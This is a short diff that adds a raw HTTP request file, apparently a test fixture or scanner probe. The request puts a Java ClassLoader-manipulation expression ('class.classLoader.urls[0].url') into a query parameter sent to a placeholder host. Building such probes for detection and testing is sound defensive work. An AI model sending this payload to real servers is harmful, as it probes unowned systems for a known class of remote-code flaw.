@@ -1,0 +1,4 @@
+GET /a?cmd="class.classLoader.urls[0].url" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
